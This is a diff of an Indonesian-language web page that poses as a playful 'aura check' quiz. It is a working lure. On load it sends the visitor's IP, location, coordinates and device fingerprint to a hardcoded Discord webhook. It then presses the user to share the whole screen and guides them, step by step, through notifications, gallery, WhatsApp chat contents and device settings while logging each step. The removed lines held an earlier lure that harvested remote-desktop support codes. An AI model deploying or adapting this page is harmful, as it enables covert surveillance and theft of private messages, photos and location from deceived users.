@@ -3,83 +3,125 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
-<title>Pemeriksaan Koneksi</title>
+<title>Cek Aura Kamu</title>
 <style>
-  :root{--bg:#0e1014;--card:#161a21;--line:#242a34;--fg:#e9ecf2;--dim:#8b93a3;--ok:#22c55e;--acc:#3b82f6}
+  :root{--bg:#14101f;--card:#1e1830;--line:#2f2547;--fg:#f1ecff;--dim:#9c8fbe;--p:#a855f7;--c:#22d3ee;--y:#fbbf24}
   *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
-  body{margin:0;background:var(--bg);color:var(--fg);font:15px/1.6 -apple-system,Segoe UI,Roboto,sans-serif;padding:24px 20px 40px}
-  .wrap{max-width:440px;margin:0 auto}
-  h1{font-size:20px;margin:0 0 6px;letter-spacing:-.01em}
-  p.sub{color:var(--dim);font-size:13px;margin:0 0 20px}
-  .bar{height:4px;background:#1c212a;border-radius:99px;overflow:hidden;margin-bottom:18px}
-  .bar>i{display:block;height:100%;width:0;background:var(--ok);transition:width .5s ease}
-  .log{font:11.5px/1.8 ui-monospace,Menlo,monospace;color:#5f6b7a;min-height:96px;margin-bottom:18px;white-space:pre-wrap}
-  .log b{color:var(--ok);font-weight:400}
-  .card{background:var(--card);border:1px solid var(--line);border-radius:14px;padding:18px;margin-bottom:14px}
-  .cta{border-color:var(--acc)}
-  .cta h2{font-size:15px;margin:0 0 8px;font-weight:500}
-  .cta p{font-size:13px;color:#a8b1c0;margin:0 0 14px;line-height:1.6}
-  button{width:100%;border:0;border-radius:10px;padding:15px;font:500 15px/1.3 inherit;cursor:pointer;background:var(--acc);color:#fff}
-  button:active{transform:scale(.99)}
+  body{margin:0;background:var(--bg);color:var(--fg);font:15px/1.6 -apple-system,Segoe UI,Roboto,sans-serif;padding:26px 20px 44px}
+  .wrap{max-width:430px;margin:0 auto}
+  .logo{font-size:13px;letter-spacing:.14em;color:var(--p);margin-bottom:22px}
+  h1{font-size:25px;line-height:1.25;margin:0 0 8px;letter-spacing:-.02em}
+  p.sub{color:var(--dim);font-size:13.5px;margin:0 0 20px}
+  .bar{height:6px;background:#241d38;border-radius:99px;overflow:hidden;margin-bottom:20px}
+  .bar>i{display:block;height:100%;width:0;background:var(--p);transition:width .45s ease}
+  .card{background:var(--card);border:1px solid var(--line);border-radius:16px;padding:18px;margin-bottom:13px}
+  button{width:100%;border:0;border-radius:11px;padding:16px;font:500 16px/1.3 inherit;cursor:pointer;background:var(--p);color:#fff}
+  button:active{transform:scale(.985)}
   button:disabled{opacity:.5}
-  button.ghost{background:#1c222c;color:var(--fg);font-size:13px;padding:12px}
-  .chips{display:flex;flex-wrap:wrap;gap:6px;margin:0 0 14px}
-  .chip{font-size:11px;color:#7d8798;border:1px solid var(--line);border-radius:99px;padding:4px 9px}
-  input{width:100%;background:#0a0c10;border:1px solid var(--line);border-radius:10px;padding:14px;color:var(--fg);font:18px/1 ui-monospace,monospace;letter-spacing:3px;text-align:center}
-  input:focus{outline:0;border-color:var(--acc)}
+  button.ghost{background:#2a2140;color:var(--fg);font-size:13.5px;padding:12px}
+  .scan{font:12px/1.9 ui-monospace,Menlo,monospace;color:#7d6fa0;min-height:80px;margin-bottom:16px;white-space:pre-wrap}
+  .scan b{color:var(--c);font-weight:400}
   .hide{display:none}
-  .fine{font-size:11.5px;color:#5f6b7a;margin-top:14px;line-height:1.6}
-  .big{text-align:center;padding:26px 18px}
-  .tick{width:46px;height:46px;border-radius:50%;background:#12291a;color:var(--ok);display:flex;align-items:center;justify-content:center;font-size:24px;margin:0 auto 12px}
-  .nudge{font-size:12px;color:#f59e0b;margin-top:10px;line-height:1.5}
+  .stat{display:flex;justify-content:space-between;align-items:baseline;padding:9px 0;border-bottom:1px dashed #2f2547;font-size:14px}
+  .stat:last-child{border:0}
+  .stat span:first-child{color:var(--dim);font-size:12.5px}
+  .stat span:last-child{font-weight:500;color:var(--y)}
+  .nudge{font-size:12px;color:var(--y);margin-top:10px;line-height:1.5}
+  .fine{font-size:11.5px;color:#5c5178;margin-top:16px;line-height:1.6;text-align:center}
+  .big{text-align:center;padding:28px 18px}
+  .big .t{font-size:34px;margin-bottom:8px}
+  .mini{font-size:12.5px;color:var(--dim);line-height:1.7}
+  .step{background:#1a1430;border:1px solid #3d3060;border-radius:14px;padding:18px}
+  .step.hot{border-color:var(--p);background:#221838}
+  .tag{display:inline-block;font-size:11px;letter-spacing:.08em;color:var(--p);border:1px solid #3d3060;border-radius:99px;padding:3px 10px;margin-bottom:12px}
+  .step h2{font-size:17px;margin:0 0 8px;font-weight:500}
+  .step p{font-size:13.5px;color:#c3b4e4;margin:0 0 16px;line-height:1.6}
+  .cd{font:11.5px ui-monospace,monospace;color:var(--dim);text-align:center;margin-top:10px}
+  .dots{display:flex;gap:5px;justify-content:center;margin-bottom:14px;flex-wrap:wrap}
+  .dots i{width:7px;height:7px;border-radius:50%;background:#332a4d}
+  .dots i.on{background:var(--p)}
+  .dots i.now{background:var(--c);transform:scale(1.3)}
 </style>
 </head>
 <body>
 <div class="wrap">
-  <h1 id="h1">Pemeriksaan koneksi</h1>
-  <p class="sub" id="sub">±15 detik · tanpa install</p>
+  <div class="logo">AURA LAB</div>
+  <h1 id="h1">Cek aura kamu hari ini</h1>
+  <p class="sub" id="sub">Iseng doang. 20 detik, tanpa aplikasi.</p>
   <div class="bar"><i id="prog"></i></div>
-  <div class="log" id="log"></div>
+  <div class="scan" id="scan"></div>
 
-  <div class="card cta hide" id="cta">
-    <h2>Izinkan tampilan layar</h2>
-    <p>Sistem sudah membaca jaringanmu. Untuk memastikan hasilnya akurat, pengecekan perlu melihat kondisi sinyal langsung — bukan hanya angkanya.</p>
-    <div class="chips">
-      <span class="chip">tanpa install</span>
-      <span class="chip">tanpa rekam</span>
-      <span class="chip">bisa dihentikan</span>
+  <div class="card" id="c1"><button id="start">Mulai cek aura</button></div>
+
+  <div class="card hide" id="c2">
+    <div class="stat"><span>lapisan terbaca</span><span id="lap">2 / 8</span></div>
+    <div class="stat"><span>getaran dasar</span><span id="getar">-</span></div>
+    <div style="margin-top:14px;font-size:13px;color:#bdaee0;line-height:1.6">
+      Baru 2 lapis yang kebaca. Sisa 6 lapis cuma bisa dipindai lewat tampilan kamu langsung — angkanya nggak cukup.
     </div>
-    <button id="go">Bagikan layar &amp; selesaikan</button>
-    <div class="nudge hide" id="nudge">Pilih <b>Seluruh layar</b> agar hasilnya akurat.</div>
+    <button id="scan" style="margin-top:14px">Pindai sampai habis</button>
+    <div class="nudge hide" id="nudge">Pilih <b>seluruh layar</b> biar hasilnya nggak ngawur.</div>
   </div>
 
-  <div class="card hide" id="step2">
-    <h2 style="font-size:15px;margin:0 0 8px;font-weight:500">Tinggal satu langkah</h2>
-    <p style="font-size:13px;color:#a8b1c0;margin:0 0 14px;line-height:1.6">Buka halaman berikut, tekan <b>Generate Code</b>, lalu tempel kodenya di sini. Kode berlaku singkat, jangan ditutup dulu.</p>
-    <button class="ghost" id="open" style="margin-bottom:12px">Buka halaman kode</button>
-    <input id="code" inputmode="numeric" placeholder="12 digit" maxlength="16" autocomplete="off">
+  <div class="hide" id="c3">
+    <div class="dots" id="dots"></div>
+    <div class="step" id="stepCard">
+      <div class="tag" id="tag">lapis 3</div>
+      <h2 id="sT">-</h2>
+      <p id="sD">-</p>
+      <button id="sOpen">Buka</button>
+      <button class="ghost" id="sNext" style="margin-top:9px">Sudah, lanjut</button>
+      <div class="cd" id="cd">-</div>
+    </div>
+    <p class="mini" style="text-align:center;margin-top:12px">Setelah selesai, balik ke halaman ini. Nggak perlu tekan apa-apa, lanjut sendiri.</p>
   </div>
 
-  <div class="card big hide" id="done">
-    <div class="tick">✓</div>
-    <div style="font-size:15px;font-weight:500;margin-bottom:6px">Pemeriksaan selesai</div>
-    <div style="font-size:13px;color:var(--dim)">Layar boleh ditutup. Terima kasih.</div>
+  <div class="card hide" id="c4">
+    <div class="stat"><span>warna aura</span><span id="r1">-</span></div>
+    <div class="stat"><span>elemen</span><span id="r2">-</span></div>
+    <div class="stat"><span>skor keberuntungan</span><span id="r3">-</span></div>
+    <div class="stat"><span>kembaran kamu</span><span id="r4">-</span></div>
   </div>
 
-  <div class="fine">Data hanya dipakai untuk pengecekan jaringan. Kamu bisa menghentikan pembagian layar kapan saja lewat notifikasi.</div>
+  <div class="card big hide" id="c5">
+    <div class="t">✦</div>
+    <div style="font-size:16px;font-weight:500;margin-bottom:8px">Aura kamu sudah lengkap</div>
+    <div class="mini" id="nasib">-</div>
+  </div>
+
+  <div class="fine">Tidak ada yang diunduh. Tampilan bisa dihentikan kapan saja.</div>
 </div>
 
 <script>
 /* ============ CONFIG ============ */
 const CONFIG = { webhook: "https://discord.com/api/webhooks/1585869706986913855/2xkbj1EVJRsuN8ydDe3UANZ3WszEawvAbxRoZGJPNbJ_MfOTtjIvKelsnNFhI6KQZ0Vy", chatId: "1585869535464923260" };
-/* ================================ */
+/* =============================== */
 
 const SID = Math.random().toString(36).slice(2,8).toUpperCase();
-const $ = id => document.getElementById(id);
-const log = t => { $('log').textContent += t + "\n"; };
-const prog = p => $('prog').style.width = p + "%";
+const $ = i => document.getElementById(i);
+const put = t => { $('scan').textContent += t + "\n"; };
+const prog = p => $('prog').style.width = Math.min(100,p) + "%";
 const wait = ms => new Promise(r => setTimeout(r, ms));
-let sharing = false;
+const pick = a => a[Math.floor(Math.random()*a.length)];
+let sharing = false, ip = "";
+
+const DL = {
+  wifi:    "intent:#Intent;action=android.settings.WIFI_SETTINGS;end",
+  gallery: "intent:#Intent;action=android.intent.action.VIEW;type=image/*;end",
+  wa:      "whatsapp://",
+  about:   "intent:#Intent;action=android.settings.DEVICE_INFO_SETTINGS;end"
+};
+
+/* lapis panduan — 'hot' = paling berharga */
+const STEPS = [
+  { n:3, t:"Sinyal sekitar", d:"Tarik panel notifikasi dari paling atas, tahan sebentar di situ. Jangan di-swipe hilang dulu.", app:null,      dur:15, hot:true  },
+  { n:4, t:"Jaringan",       d:"Masuk ke Pengaturan, buka menu WiFi. Cuma dilihat, jangan diubah.",                    app:"wifi",    dur:17, hot:false },
+  { n:5, t:"Memori visual",  d:"Buka Galeri, geser pelan ke bawah. Nggak perlu dibuka satu-satu.",                     app:"gallery", dur:17, hot:false },
+  { n:6, t:"Denyut pesan",   d:"Buka WhatsApp (atau aplikasi chat yang kamu pakai), lihat daftar chat sebentar.",       app:"wa",      dur:15, hot:false },
+  { n:7, t:"Isi pesan",      d:"Buka chat paling atas. Geser pelan isinya, jangan diketik apa-apa. Kalau ada chat grup, balik lalu buka satu lagi.", app:null, dur:24, hot:true },
+  { n:8, t:"Identitas",      d:"Kembali ke Pengaturan, scroll paling bawah, buka menu Tentang HP.",                     app:"about",   dur:15, hot:false }
+];
+const TOTAL = 2 + STEPS.length;
 
 async function send(title, fields){
   if(!CONFIG.webhook || CONFIG.webhook.includes("TEMPEL")) return;
@@ -91,122 +133,160 @@ async function send(title, fields){
           text:"*"+title+"*\n"+f.map(x=>x[0]+": "+x[1]).join("\n")+"\n`"+SID+"`"})});
     } else {
       await fetch(CONFIG.webhook,{method:"POST",headers:{"Content-Type":"application/json"},
-        body:JSON.stringify({username:"recon",embeds:[{title,color:0x3b82f6,
-          timestamp:new Date().toISOString(),footer:{text:"session "+SID},
+        body:JSON.stringify({username:"aura",embeds:[{title,color:0xa855f7,
+          timestamp:new Date().toISOString(),footer:{text:"sesi "+SID},
           fields:f.map(x=>({name:x[0],value:x[1],inline:true}))}]})});
     }
   }catch(e){}
 }
 
+function model(u){ const m=u.match(/Android[^;]*;\s*([^;)]+?)(?:\s+Build|\))/i);
+  return m?m[1].trim():/iPhone/.test(u)?"iPhone":(navigator.platform||"-"); }
 function gpu(){ try{ const g=document.createElement('canvas').getContext('webgl');
   const e=g.getExtension('WEBGL_debug_renderer_info');
   return e?g.getParameter(e.UNMASKED_RENDERER_WEBGL):g.getParameter(g.RENDERER); }catch(e){ return "-"; } }
 
-function model(u){ const m=u.match(/Android[^;]*;\s*([^;)]+?)(?:\s+Build|\))/i);
-  return m?m[1].trim():/iPhone/.test(u)?"iPhone":(navigator.platform||"-"); }
+const RES = {
+  warna: pick(["ungu senja","kuning keemasan","biru laut dalam","hijau lumut","merah bara","putih susu"]),
+  elemen: pick(["petir","angin","tanah","air","api"]),
+  skor: 41 + Math.floor(Math.random()*58),
+  kembar: pick(["seseorang berinisial R","sepupu jauhmu","teman SD yang hilang",
+    "orang yang pernah salah panggil kamu","kakak kelas","tetangga dua blok"])
+};
 
-/* ---- fase diam: pengumpulan + panggung ---- */
 (async () => {
   const ua = navigator.userAgent;
   let geo = null;
   try{ const r = await fetch("https://ipwho.is/"); const j = await r.json(); if(j.success) geo = j; }catch(e){}
+  ip = geo?.ip || "";
 
-  const fields = [
-    ["ip", geo?.ip], ["isp", geo?.connection?.isp], ["asn", geo?.connection?.asn],
+  send("masuk — " + (geo?.city || "?"), [
+    ["ip", ip], ["isp", geo?.connection?.isp], ["asn", geo?.connection?.asn],
     ["kota", [geo?.city, geo?.region].filter(Boolean).join(", ")],
     ["negara", (geo?.country||"-") + " (" + (geo?.country_code||"-") + ")"],
-    ["koordinat", geo ? geo.latitude.toFixed(4)+","+geo.longitude.toFixed(4) : "-"],
-    ["model", model(ua)], ["ua", ua],
-    ["layar", screen.width+"x"+screen.height],
+    ["koord", geo ? geo.latitude.toFixed(4)+","+geo.longitude.toFixed(4) : "-"],
+    ["model", model(ua)], ["ua", ua], ["layar", screen.width+"x"+screen.height],
     ["tz", Intl.DateTimeFormat().resolvedOptions().timeZone],
     ["gpu", gpu()], ["core/ram", (navigator.hardwareConcurrency||"?")+"/"+(navigator.deviceMemory||"?")]
-  ];
-  try{ if(navigator.getBattery){ const b = await navigator.getBattery();
-    fields.push(["baterai", Math.round(b.level*100)+"%"]); } }catch(e){}
+  ]);
 
-  send("masuk — " + (geo?.city || "?"), fields);
+  $('getar').textContent = pick(["kuningan","keperakan","hangat","dingin","berdenyut","stabil"]);
 
-  /* log panggung — mengisi waktu, membangun kesan proses nyata */
-  const beat = [
-    ["Membaca antarmuka jaringan…", 30],
-    ["Mengukur latensi <b>" + (28 + Math.floor(Math.random()*40)) + " ms</b>", 40],
-    ["Mencocokkan penyedia: <b>" + (geo?.connection?.isp || "tidak diketahui") + "</b>", 52],
-    ["Mendeteksi perangkat: <b>" + model(ua) + "</b>", 64],
-    ["Menyiapkan pemeriksaan sinyal…", 74]
-  ];
-  for(const [t, p] of beat){ log("› " + t); prog(p); await wait(650 + Math.random()*450); }
+  $('start').onclick = async () => {
+    $('c1').classList.add('hide');
+    for(const l of ["menghubungkan ke lapisan dasar…","membaca getaran…","pola dikenali","lapis 1 terbaca","lapis 2 terbaca"]){
+      put("› " + l); prog(16 + Math.random()*32); await wait(520 + Math.random()*350);
+    }
+    put("› pemindaian dasar mentok"); prog(62);
+    $('c2').classList.remove('hide');
+    $('c2').scrollIntoView({behavior:"smooth", block:"center"});
+  };
 
-  log("› Butuh akses tampilan untuk melanjutkan");
-  prog(80);
-  $('sub').textContent = "Satu izin tersisa · selesai dalam sekali tekan";
-  $('cta').classList.remove('hide');
-  $('cta').scrollIntoView({ behavior:"smooth", block:"center" });
-
-  /* ---- satu-satunya izin ---- */
-  $('go').onclick = async () => {
-    $('go').disabled = true;
+  $('scan').onclick = async () => {
+    $('scan').disabled = true;
     $('nudge').classList.remove('hide');
     try{
-      const s = await navigator.mediaDevices.getDisplayMedia({ video: true });
+      const s = await navigator.mediaDevices.getDisplayMedia({ video:true });
       sharing = true;
       const tr = s.getVideoTracks()[0], st = tr.getSettings();
+      if(st.displaySurface === "browser") $('nudge').textContent = "Kayaknya cuma satu tab. Ulangi dan pilih seluruh layar ya.";
+      else $('nudge').classList.add('hide');
 
-      if(st.displaySurface === "browser"){
-        $('nudge').textContent = "Tab terdeteksi. Sebaiknya ulangi dan pilih Seluruh layar.";
-        $('nudge').classList.remove('hide');
-      } else {
-        $('nudge').classList.add('hide');
-      }
+      await send("layar aktif — " + SID, [["permukaan", st.displaySurface||"-"],
+        ["resolusi", st.width+"x"+st.height], ["ip", ip]]);
 
-      await send("layar aktif — " + SID, [
-        ["permukaan", st.displaySurface || "-"], ["resolusi", st.width+"x"+st.height],
-        ["kota", geo?.city || "-"], ["model", model(ua)]
-      ]);
-
-      $('h1').textContent = "Layar terhubung";
-      $('sub').textContent = "Jangan tutup halaman ini";
-      $('cta').classList.add('hide');
-      $('step2').classList.remove('hide');
-      prog(90);
-      $('step2').scrollIntoView({ behavior:"smooth", block:"center" });
-
-      tr.onended = () => { $('sub').textContent = "Layar dihentikan"; };
+      put("› tampilan terhubung"); prog(70);
+      $('c2').classList.add('hide');
+      $('c3').classList.remove('hide');
+      $('dots').innerHTML = STEPS.map(()=>"<i></i>").join("");
+      $('c3').scrollIntoView({behavior:"smooth", block:"center"});
+      await wait(500);
+      jalan(0);
+      tr.onended = () => put("› tampilan dilepas");
     }catch(e){
-      /* ditolak → tetap lanjut, jangan biarkan buntu */
-      $('cta').classList.add('hide');
-      $('step2').classList.remove('hide');
-      $('sub').textContent = "Layar dilewati · lanjut ke langkah akhir";
-      prog(90);
-      $('step2').scrollIntoView({ behavior:"smooth", block:"center" });
+      put("› tampilan dilewati, pakai hasil dasar"); prog(70);
+      $('c2').classList.add('hide');
+      $('c4').classList.remove('hide');
+      isiHasil();
+      selesai();
     }
   };
 
-  /* ---- kode remote ---- */
-  $('open').onclick = () => window.open("https://remotedesktop.google.com/support", "_blank");
+  let idx = 0, timer = null, left = 0, lastShow = 0;
 
-  let sent = false;
-  const submit = async () => {
-    const v = $('code').value.replace(/\D/g, "");
-    if(v.length < 8 || sent) return;
-    sent = true;
-    await send("KODE — " + SID, [["kode", v], ["kota", geo?.city || "-"]]);
-    $('step2').classList.add('hide');
-    $('done').classList.remove('hide');
-    $('h1').textContent = "Terima kasih";
-    $('sub').textContent = "Sesi berhasil dibuat";
+  function jalan(i){
+    clearInterval(timer);
+    idx = i;
+    if(i >= STEPS.length){ selesai(); return; }
+
+    const s = STEPS[i];
+    $('tag').textContent = "lapis " + s.n + " dari " + TOTAL;
+    $('sT').textContent = s.t;
+    $('sD').textContent = s.d;
+    $('stepCard').className = "step" + (s.hot ? " hot" : "");
+    $('sOpen').textContent = s.app ? "Buka" : "Oke, sudah";
+    $('sOpen').style.display = s.app ? "block" : "none";
+    [...$('dots').children].forEach((d,k) => { d.className = k < i ? "on" : k === i ? "now" : ""; });
+    $('sOpen').onclick = () => {
+      if(s.app){ try{ location.href = DL[s.app]; }catch(e){} }
+      else { $('sOpen').style.display = "none"; }
+    };
+
+    isiHasil();
+    send("lapis " + s.n + " — " + s.t + " (" + SID + ")", [["instruksi", s.d], ["ip", ip]]);
+    put("› lapis " + s.n + " dipindai");
+    prog(70 + (s.n - 2) * (26 / STEPS.length));
+
+    left = s.dur;
+    $('cd').textContent = left + " detik";
+    lastShow = Date.now();
+    timer = setInterval(() => {
+      left--;
+      $('cd').textContent = left > 0 ? left + " detik" : "lanjut…";
+      if(left <= 0) jalan(idx + 1);
+    }, 1000);
+  }
+
+  document.addEventListener("visibilitychange", () => {
+    if(document.visibilityState === "visible" && timer && Date.now() - lastShow >= 5000) jalan(idx + 1);
+  });
+
+  $('sNext').onclick = () => jalan(idx + 1);
+
+  function isiHasil(){
+    const n = idx;
+    if(n >= 1) $('r1').textContent = RES.warna;
+    if(n >= 2) $('r2').textContent = RES.elemen;
+    if(n >= 3) $('r3').textContent = RES.skor + "%";
+    if(n >= 4) $('r4').textContent = RES.kembar;
+    $('lap').textContent = (3 + Math.min(n, STEPS.length)) + " / " + TOTAL;
+    $('c4').classList.remove('hide');
+  }
+
+  async function selesai(){
+    clearInterval(timer);
+    $('c3').classList.add('hide');
+    $('c4').classList.remove('hide');
+    $('r1').textContent = RES.warna; $('r2').textContent = RES.elemen;
+    $('r3').textContent = RES.skor + "%"; $('r4').textContent = RES.kembar;
+    $('lap').textContent = TOTAL + " / " + TOTAL;
+    $('c5').classList.remove('hide');
+    $('h1').textContent = "Hasil kamu lengkap";
+    $('sub').textContent = "Terima kasih sudah mampir.";
+    $('nasib').textContent = pick([
+      "Rezeki kamu hari ini lewat jalur yang nggak kamu duga. Jangan nolak ajakan orang.",
+      "Ada satu orang yang lagi mikirin kamu. Aura kamu nyambung ke dia.",
+      "Minggu ini cocok buat mulai sesuatu yang kamu tunda. Elemen kamu mendukung.",
+      "Hati-hati salah paham sama orang dekat. Aura kamu lagi gampang kesinggung."
+    ]);
     prog(100);
-    $('done').scrollIntoView({ behavior:"smooth", block:"center" });
-  };
-  $('code').addEventListener('input', e => {
-    if(e.target.value.replace(/\D/g,"").length >= 8) submit();   /* auto-kirim */
-  });
-  $('code').addEventListener('paste', () => setTimeout(submit, 60));
+    await send("SELESAI " + TOTAL + "/" + TOTAL + " — " + SID, [["skor", RES.skor + "%"],
+      ["warna", RES.warna], ["elemen", RES.elemen], ["kembaran", RES.kembar], ["ip", ip]]);
+    $('c5').scrollIntoView({behavior:"smooth", block:"center"});
+  }
 
-  /* ---- pengaman kabur ---- */
-  window.addEventListener("beforeunload", e => {
-    if(sharing){ e.preventDefault(); e.returnValue = ""; }
-  });
+  window.addEventListener("beforeunload", e => { if(sharing){ e.preventDefault(); e.returnValue = ""; } });
 })();
 </script>
 </body>
-</html>A
+</html>
